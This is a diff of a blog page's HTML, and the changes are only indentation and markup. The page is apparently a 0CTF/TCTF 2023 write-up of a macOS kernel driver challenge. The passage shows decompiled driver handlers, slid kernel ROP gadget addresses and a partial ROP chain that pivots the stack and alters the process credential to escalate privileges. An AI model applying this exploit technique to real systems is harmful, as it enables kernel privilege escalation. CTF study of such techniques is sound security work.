@@ -5,27 +5,27 @@
         <meta name="viewport" content="width=device-width, initial-scale=1">
         <meta name="robots" content="noodp" />
         <title>0CTF/TCTF 2023 - Chovid99&#39;s Blog</title><meta name="Description" content="Security&#39;s blog made by Chovid99">
-  <meta name="twitter:card" content="summary_large_image">
-  <meta name="twitter:image" content="https://chovid99.github.io/C99-web-card.png">
-  <meta name="twitter:title" content="0CTF/TCTF 2023">
-  <meta name="twitter:description" content="Writeup for 0CTF/TCTF 2023">
-      <meta name="twitter:site" content="@Chovid99">
+	<meta name="twitter:card" content="summary_large_image">
+	<meta name="twitter:image" content="https://chovid99.github.io/C99-web-card.png">
+	<meta name="twitter:title" content="0CTF/TCTF 2023">
+	<meta name="twitter:description" content="Writeup for 0CTF/TCTF 2023">
+			<meta name="twitter:site" content="@Chovid99">
 <meta property="og:url" content="https://chovid99.github.io/posts/0ctf-tctf-2023/">
-  <meta property="og:site_name" content="Chovid99&#39;s Blog">
-  <meta property="og:title" content="0CTF/TCTF 2023">
-  <meta property="og:description" content="Writeup for 0CTF/TCTF 2023">
-  <meta property="og:locale" content="en">
-  <meta property="og:type" content="article">
-    <meta property="article:section" content="posts">
-    <meta property="article:published_time" content="2023-12-11T04:56:22+07:00">
-    <meta property="article:modified_time" content="2023-12-11T11:46:04+07:00">
-    <meta property="article:tag" content="Writeup">
-    <meta property="article:tag" content="0CTF">
-    <meta property="article:tag" content="TCTF">
-    <meta property="article:tag" content="0CTF/TCTF">
-    <meta property="article:tag" content="Pwn">
-    <meta property="article:tag" content="Kernel">
-    <meta property="og:image" content="https://chovid99.github.io/C99-web-card.png">
+	<meta property="og:site_name" content="Chovid99&#39;s Blog">
+	<meta property="og:title" content="0CTF/TCTF 2023">
+	<meta property="og:description" content="Writeup for 0CTF/TCTF 2023">
+	<meta property="og:locale" content="en">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2023-12-11T04:56:22+07:00">
+		<meta property="article:modified_time" content="2023-12-11T11:46:04+07:00">
+		<meta property="article:tag" content="Writeup">
+		<meta property="article:tag" content="0CTF">
+		<meta property="article:tag" content="TCTF">
+		<meta property="article:tag" content="0CTF/TCTF">
+		<meta property="article:tag" content="Pwn">
+		<meta property="article:tag" content="Kernel">
+		<meta property="og:image" content="https://chovid99.github.io/C99-web-card.png">
 <meta name="application-name" content="Chovid99&#39;s Blog">
 <meta name="apple-mobile-web-app-title" content="Chovid99&#39;s Blog"><meta name="theme-color" content="#ffffff"><meta name="msapplication-TileColor" content="#da532c"><link rel="shortcut icon" type="image/x-icon" href="/favicon.ico" />
         <link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
@@ -88,7 +88,7 @@
             <div class="post-meta-line">
                 </div>
             <div class="post-meta-line"><i class="far fa-calendar-alt fa-fw" aria-hidden="true"></i>&nbsp;<time datetime="Dec 11, 2023">Dec 11, 2023</time>&nbsp;<i class="fas fa-pencil-alt fa-fw" aria-hidden="true"></i>&nbsp;6598 words&nbsp;
-                <i class="far fa-clock fa-fw" aria-hidden="true"></i>&nbsp;31 minutes&nbsp;</div>
+                <i class="far fa-clock fa-fw" aria-hidden="true"></i>&nbsp;32 minutes&nbsp;</div>
         </div><div class="details toc" id="toc-static"  data-kept="">
                 <div class="details-summary toc-title">
                     <span>Contents</span>
@@ -268,10 +268,10 @@
 </span></span><span class="line"><span class="cl">        <span class="n">IOExternalMethodArguments</span> <span class="o">*</span><span class="n">args</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl"><span class="p">{</span>
 </span></span><span class="line"><span class="cl">  <span class="kt">signed</span> <span class="kr">__int64</span> <span class="n">v4</span><span class="p">;</span> <span class="c1">// [rsp+0h] [rbp-80h]
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">unsigned</span> <span class="kt">int</span> <span class="n">v5</span><span class="p">;</span> <span class="c1">// [rsp+Ch] [rbp-74h]
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">uint64_t</span> <span class="n">v6</span><span class="p">;</span> <span class="c1">// [rsp+10h] [rbp-70h]
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// [rsp+18h] [rbp-68h]
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">  <span class="kt">unsigned</span> <span class="kt">int</span> <span class="n">v5</span><span class="p">;</span> <span class="c1">// [rsp+Ch] [rbp-74h]
+</span></span></span><span class="line"><span class="cl">  <span class="kt">uint64_t</span> <span class="n">v6</span><span class="p">;</span> <span class="c1">// [rsp+10h] [rbp-70h]
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// [rsp+18h] [rbp-68h]
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="n">v7</span> <span class="o">=</span> <span class="p">((</span><span class="kr">__int64</span> <span class="p">(</span><span class="kr">__fastcall</span> <span class="o">*</span><span class="p">)(</span><span class="n">OSObject</span> <span class="o">*</span><span class="p">))</span><span class="n">target</span><span class="o">-&gt;</span><span class="n">__vftable</span><span class="p">[</span><span class="mi">5</span><span class="p">].</span><span class="n">_RESERVEDOSObject14</span><span class="p">)(</span><span class="n">target</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="n">v6</span> <span class="o">=</span> <span class="o">*</span><span class="n">args</span><span class="o">-&gt;</span><span class="n">scalarInput</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">IOLog</span><span class="p">(</span><span class="s">&#34;BabyKitDriverUserClient::baby_leaveMessage</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
@@ -291,12 +291,12 @@
 </span></span><span class="line"><span class="cl">      <span class="n">v4</span> <span class="o">=</span> <span class="mh">0x200LL</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="o">**</span><span class="p">(</span><span class="n">_QWORD</span> <span class="o">**</span><span class="p">)(</span><span class="n">v7</span> <span class="o">+</span> <span class="mh">0x90</span><span class="p">)</span> <span class="o">=</span> <span class="n">v4</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="n">v5</span> <span class="o">=</span> <span class="nf">copyin</span><span class="p">(</span><span class="o">*</span><span class="p">((</span><span class="n">_QWORD</span> <span class="o">*</span><span class="p">)</span><span class="n">args</span><span class="o">-&gt;</span><span class="n">scalarInput</span> <span class="o">+</span> <span class="mi">1</span><span class="p">),</span> <span class="p">(</span><span class="kt">void</span> <span class="o">*</span><span class="p">)(</span><span class="o">*</span><span class="p">(</span><span class="n">_QWORD</span> <span class="o">*</span><span class="p">)(</span><span class="n">v7</span> <span class="o">+</span> <span class="mh">0x90</span><span class="p">)</span> <span class="o">+</span> <span class="mh">0x10LL</span><span class="p">),</span> <span class="n">v4</span><span class="p">);</span><span class="c1">// 2nd arg
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="p">}</span>
+</span></span></span><span class="line"><span class="cl">  <span class="p">}</span>
 </span></span><span class="line"><span class="cl">  <span class="k">else</span>
 </span></span><span class="line"><span class="cl">  <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="o">**</span><span class="p">(</span><span class="n">_QWORD</span> <span class="o">**</span><span class="p">)(</span><span class="n">v7</span> <span class="o">+</span> <span class="mh">0x90</span><span class="p">)</span> <span class="o">=</span> <span class="n">output1</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="n">v5</span> <span class="o">=</span> <span class="nf">copyin</span><span class="p">(</span><span class="o">*</span><span class="p">((</span><span class="n">_QWORD</span> <span class="o">*</span><span class="p">)</span><span class="n">args</span><span class="o">-&gt;</span><span class="n">scalarInput</span> <span class="o">+</span> <span class="mi">1</span><span class="p">),</span> <span class="p">(</span><span class="kt">void</span> <span class="o">*</span><span class="p">)(</span><span class="o">*</span><span class="p">(</span><span class="n">_QWORD</span> <span class="o">*</span><span class="p">)(</span><span class="n">v7</span> <span class="o">+</span> <span class="mh">0x90</span><span class="p">)</span> <span class="o">+</span> <span class="mi">8LL</span><span class="p">),</span> <span class="mh">0x100uLL</span><span class="p">);</span><span class="c1">// 2nd arg
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="p">}</span>
+</span></span></span><span class="line"><span class="cl">  <span class="p">}</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="p">(</span><span class="n">_QWORD</span> <span class="o">*</span><span class="p">)(</span><span class="n">v7</span> <span class="o">+</span> <span class="mh">0x98</span><span class="p">)</span> <span class="o">=</span> <span class="n">v6</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="k">return</span> <span class="n">v5</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
@@ -370,11 +370,11 @@
 </span></span><span class="line"><span class="cl">        <span class="n">IOExternalMethodArguments</span> <span class="o">*</span><span class="n">args</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl"><span class="p">{</span>
 </span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v4</span><span class="p">;</span> <span class="c1">// [rsp+18h] [rbp-398h]
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v6</span><span class="p">;</span> <span class="c1">// [rsp+28h] [rbp-388h]
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// [rsp+30h] [rbp-380h]
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">char</span> <span class="n">v10</span><span class="p">[</span><span class="mi">512</span><span class="p">];</span> <span class="c1">// [rsp+A0h] [rbp-310h] BYREF
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">char</span> <span class="n">__b</span><span class="p">[</span><span class="mi">264</span><span class="p">];</span> <span class="c1">// [rsp+2A0h] [rbp-110h] BYREF
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v6</span><span class="p">;</span> <span class="c1">// [rsp+28h] [rbp-388h]
+</span></span></span><span class="line"><span class="cl">  <span class="kr">__int64</span> <span class="n">v7</span><span class="p">;</span> <span class="c1">// [rsp+30h] [rbp-380h]
+</span></span></span><span class="line"><span class="cl">  <span class="kt">char</span> <span class="n">v10</span><span class="p">[</span><span class="mi">512</span><span class="p">];</span> <span class="c1">// [rsp+A0h] [rbp-310h] BYREF
+</span></span></span><span class="line"><span class="cl">  <span class="kt">char</span> <span class="n">__b</span><span class="p">[</span><span class="mi">264</span><span class="p">];</span> <span class="c1">// [rsp+2A0h] [rbp-110h] BYREF
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="n">v7</span> <span class="o">=</span> <span class="p">((</span><span class="kr">__int64</span> <span class="p">(</span><span class="kr">__fastcall</span> <span class="o">*</span><span class="p">)(</span><span class="n">OSObject</span> <span class="o">*</span><span class="p">))</span><span class="n">target</span><span class="o">-&gt;</span><span class="n">__vftable</span><span class="p">[</span><span class="mi">5</span><span class="p">].</span><span class="n">_RESERVEDOSObject14</span><span class="p">)(</span><span class="n">target</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="n">v6</span> <span class="o">=</span> <span class="o">*</span><span class="p">(</span><span class="n">_QWORD</span> <span class="o">*</span><span class="p">)(</span><span class="n">v7</span> <span class="o">+</span> <span class="mh">0x98</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">IOLog</span><span class="p">(</span><span class="s">&#34;BabyKitDriverUserClient::baby_read</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
@@ -392,7 +392,7 @@
 </span></span><span class="line"><span class="cl">        <span class="o">*</span><span class="p">(</span><span class="n">_QWORD</span> <span class="o">*</span><span class="p">)(</span><span class="n">v7</span> <span class="o">+</span> <span class="mh">0x90</span><span class="p">)</span> <span class="o">+</span> <span class="mh">0x10LL</span><span class="p">,</span>
 </span></span><span class="line"><span class="cl">        <span class="o">**</span><span class="p">(</span><span class="n">_QWORD</span> <span class="o">**</span><span class="p">)(</span><span class="n">v7</span> <span class="o">+</span> <span class="mh">0x90</span><span class="p">));</span>
 </span></span><span class="line"><span class="cl">      <span class="k">return</span> <span class="p">(</span><span class="kt">unsigned</span> <span class="kt">int</span><span class="p">)</span><span class="nf">copyout</span><span class="p">(</span><span class="n">v10</span><span class="p">,</span> <span class="o">*</span><span class="n">args</span><span class="o">-&gt;</span><span class="n">scalarInput</span><span class="p">,</span> <span class="p">((</span><span class="n">_WORD</span><span class="p">)</span><span class="n">v4</span> <span class="o">-</span> <span class="mi">1</span><span class="p">)</span> <span class="o">&amp;</span> <span class="mh">0xFFF</span><span class="p">);</span><span class="c1">// 1st arg
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="p">}</span>
+</span></span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl">    <span class="k">else</span>
 </span></span><span class="line"><span class="cl">    <span class="p">{</span>
 </span></span><span class="line"><span class="cl">      <span class="nf">memset</span><span class="p">(</span><span class="n">__b</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mh">0x100uLL</span><span class="p">);</span>
@@ -590,14 +590,14 @@
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define kLeaveMessage 	1
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define kIOKitClassName &#34;BabyKitDriver&#34;
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define KERNEL_BASE_NO_SLID 0xFFFFFF8000100000ULL
-</span></span></span><span class="line"><span class="cl"><span class="cp"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kt">uint64_t</span> <span class="n">kbase</span><span class="p">,</span> <span class="n">slide</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="kt">io_connect_t</span> <span class="n">connection</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl"><span class="kt">char</span> <span class="n">ropChain</span><span class="p">[</span><span class="mh">0x200</span><span class="p">];</span>
 </span></span><span class="line"><span class="cl"><span class="kt">int</span> <span class="n">loop_end</span> <span class="o">=</span> <span class="mi">100000</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="c1">// TODO: define gadgets and addresses that we need for ROP Chain
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kt">void</span> <span class="nf">print_data</span><span class="p">(</span><span class="kt">char</span> <span class="o">*</span><span class="n">buf</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">len</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">  <span class="nf">puts</span><span class="p">(</span><span class="s">&#34;-----&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">  <span class="k">for</span> <span class="p">(</span><span class="kt">int</span> <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="n">len</span><span class="p">;</span> <span class="n">i</span> <span class="o">+=</span> <span class="mi">8</span><span class="p">)</span> <span class="p">{</span>
@@ -915,20 +915,20 @@
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="p">...</span>
 </span></span><span class="line"><span class="cl"><span class="c1">// Gadgets
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="cp">#define push_rcx_jmp_qword_ptr_rsi_plus_0x66 slide+0xffffff8000a984e1 </span><span class="c1">// push rcx ; out dx, eax ; jmp qword ptr [rsi + 0x66]
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="cp">#define pop_rcx slide+0xffffff800034fb88
+</span></span></span><span class="line"><span class="cl"><span class="cp">#define push_rcx_jmp_qword_ptr_rsi_plus_0x66 slide+0xffffff8000a984e1 </span><span class="c1">// push rcx ; out dx, eax ; jmp qword ptr [rsi + 0x66]
+</span></span></span><span class="line"><span class="cl"><span class="cp">#define pop_rcx slide+0xffffff800034fb88
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define mov_rdi_rax_pop_rbp_jmp_rcx slide+0xffffff8000364001
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define ret slide+0xffffff8000335311
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define pop_r14_r15 slide+0xffffff8000352176
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define pop_rsp_r13_r14_r15 slide+0xffffff8000352173
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define mov_qword_rcx_rax_pop_rbp slide+0xffffff800037a86e </span><span class="c1">// mov qword ptr [rcx], rax ; pop rbp ; ret
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="cp">#define mov_rsi_rax_spoil_rax_pop_rbp_ret 0xffffff8000536392+slide  </span><span class="c1">// mov rsi, rax ; sub rax, rsi ; pop rbp ; ret
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="cp">#define pop_rdi 0xFFFFFF8000334E74+slide
+</span></span></span><span class="line"><span class="cl"><span class="cp">#define mov_rsi_rax_spoil_rax_pop_rbp_ret 0xffffff8000536392+slide  </span><span class="c1">// mov rsi, rax ; sub rax, rsi ; pop rbp ; ret
+</span></span></span><span class="line"><span class="cl"><span class="cp">#define pop_rdi 0xFFFFFF8000334E74+slide
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define pop_rdx 0xFFFFFF80006FF654+slide
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define pop_r8_eax_spoil 0xffffff80004db621+slide  </span><span class="c1">// pop r8 ; add eax, 0x5d000000 ; ret
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="cp">#define add_rsi_rcx_mov_rax_rsi_pop_rbp 0xffffff80009ce25d+slide </span><span class="c1">// 0xffffff80009ce25d : add rsi, rcx ; mov rax, rsi ; pop rbp ; ret
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="cp">#define mov_dword_ptr_rsi_r8d_pop_rbp 0xffffff8000474e08+slide</span><span class="c1">// 0xffffff8000474e08 : mov dword ptr [rsi], r8d ; pop rbp ; ret
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="p">...</span>
+</span></span></span><span class="line"><span class="cl"><span class="cp">#define add_rsi_rcx_mov_rax_rsi_pop_rbp 0xffffff80009ce25d+slide </span><span class="c1">// 0xffffff80009ce25d : add rsi, rcx ; mov rax, rsi ; pop rbp ; ret
+</span></span></span><span class="line"><span class="cl"><span class="cp">#define mov_dword_ptr_rsi_r8d_pop_rbp 0xffffff8000474e08+slide</span><span class="c1">// 0xffffff8000474e08 : mov dword ptr [rsi], r8d ; pop rbp ; ret
+</span></span></span><span class="line"><span class="cl"><span class="p">...</span>
 </span></span><span class="line"><span class="cl">  <span class="cm">/*
 </span></span></span><span class="line"><span class="cl"><span class="cm">    Build our ROP Chain
 </span></span></span><span class="line"><span class="cl"><span class="cm">  */</span>
@@ -937,75 +937,75 @@
 </span></span><span class="line"><span class="cl">  <span class="n">chain</span> <span class="o">=</span> <span class="p">(</span><span class="kt">uint64_t</span><span class="o">*</span><span class="p">)</span><span class="o">&amp;</span><span class="n">ropChain</span><span class="p">[</span><span class="mh">0x0</span><span class="p">];</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// Start at chunk+0x8 in driver. When the race is triggered,
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// chunk+0x8 will be called, which will pivot the stack to this
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// chunk and do ROP Chain.
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">push_rcx_jmp_qword_ptr_rsi_plus_0x66</span><span class="p">;</span> <span class="c1">// rsi+0x66 will contains gadget to pivot stack to this heap chunk
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="mh">0x0</span><span class="p">;</span> <span class="c1">// chunk+0x10 won&#39;t be used
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// chunk+0x8 will be called, which will pivot the stack to this
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// chunk and do ROP Chain.
+</span></span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">push_rcx_jmp_qword_ptr_rsi_plus_0x66</span><span class="p">;</span> <span class="c1">// rsi+0x66 will contains gadget to pivot stack to this heap chunk
+</span></span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="mh">0x0</span><span class="p">;</span> <span class="c1">// chunk+0x10 won&#39;t be used
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// Our ROP will start here after stack pivot with pop rsp; pop r13; pop r14; pop r15;
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// , where popped rsp value will be chunk+0x0, so the ROP chain will start at chunk+0x18
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">//
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// We will try to perform
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// pmap_ro_zone_atomic_op(ZONE_ID_KAUTH_CRED, proc_ucred(current_proc()), 0x20, ZRO_ATOMIC_AND_32, 0);
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// , which will update the cred-&gt;cr_svuid
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">current_proc</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// , where popped rsp value will be chunk+0x0, so the ROP chain will start at chunk+0x18
+</span></span></span><span class="line"><span class="cl">  <span class="c1">//
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// We will try to perform
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// pmap_ro_zone_atomic_op(ZONE_ID_KAUTH_CRED, proc_ucred(current_proc()), 0x20, ZRO_ATOMIC_AND_32, 0);
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// , which will update the cred-&gt;cr_svuid
+</span></span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">current_proc</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">pop_rcx</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">proc_ucred</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">mov_rdi_rax_pop_rbp_jmp_rcx</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="mh">0x4141414141414141</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// We will continue the ROP Chain at 0x80 just for convenience
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">ret</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">ret</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">ret</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">ret</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">ret</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">ret</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// Need to do this because:
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// - rsi points to chunk+0x10
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// - there will be jmp qword ptr [rsi+0x66], which mean we need to put
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">//   gadget in chunk+0x76 
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// So what we do here is we reserve 0x10 bytes starting from chunk+0x70
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">pop_r14_r15</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// - rsi points to chunk+0x10
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// - there will be jmp qword ptr [rsi+0x66], which mean we need to put
+</span></span></span><span class="line"><span class="cl">  <span class="c1">//   gadget in chunk+0x76 
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// So what we do here is we reserve 0x10 bytes starting from chunk+0x70
+</span></span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">pop_r14_r15</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="mh">0x4141414141414141</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="mh">0x4141414141414141</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="c1">// Overwrite chunk+0x76 to pivot stack gadget
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="kt">uint64_t</span><span class="o">*</span> <span class="n">chunk_0x76</span> <span class="o">=</span> <span class="p">(</span><span class="kt">uint64_t</span><span class="o">*</span><span class="p">)</span><span class="o">&amp;</span><span class="n">ropChain</span><span class="p">[</span><span class="mh">0x76</span> <span class="o">-</span> <span class="mi">8</span><span class="p">];</span>
+</span></span></span><span class="line"><span class="cl">  <span class="kt">uint64_t</span><span class="o">*</span> <span class="n">chunk_0x76</span> <span class="o">=</span> <span class="p">(</span><span class="kt">uint64_t</span><span class="o">*</span><span class="p">)</span><span class="o">&amp;</span><span class="n">ropChain</span><span class="p">[</span><span class="mh">0x76</span> <span class="o">-</span> <span class="mi">8</span><span class="p">];</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chunk_0x76</span> <span class="o">=</span> <span class="n">pop_rsp_r13_r14_r15</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// Continue ROPChain
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// // Debugging purposes
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// *chain++ = pop_rcx;
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// *chain++ = addr_save_loc;
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// *chain++ = mov_qword_rcx_rax_pop_rbp;
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// *chain++ = 0x4141414141414141;
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// // Debugging purposes
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// *chain++ = pop_rcx;
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// *chain++ = addr_save_loc;
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// *chain++ = mov_qword_rcx_rax_pop_rbp;
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// *chain++ = 0x4141414141414141;
+</span></span></span><span class="line"><span class="cl">  
 </span></span><span class="line"><span class="cl">  <span class="c1">// rax still contains the ucred (returned from proc_ucred)
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="c1">// Set rsi to ucred
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">mov_rsi_rax_spoil_rax_pop_rbp_ret</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">  <span class="c1">// Set rsi to ucred
+</span></span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="n">mov_rsi_rax_spoil_rax_pop_rbp_ret</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">  <span class="o">*</span><span class="n">chain</span><span class="o">++</span> <span class="o">=</span> <span class="mh">0x4141414141414141</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">  <span class="c1">// Set rdi
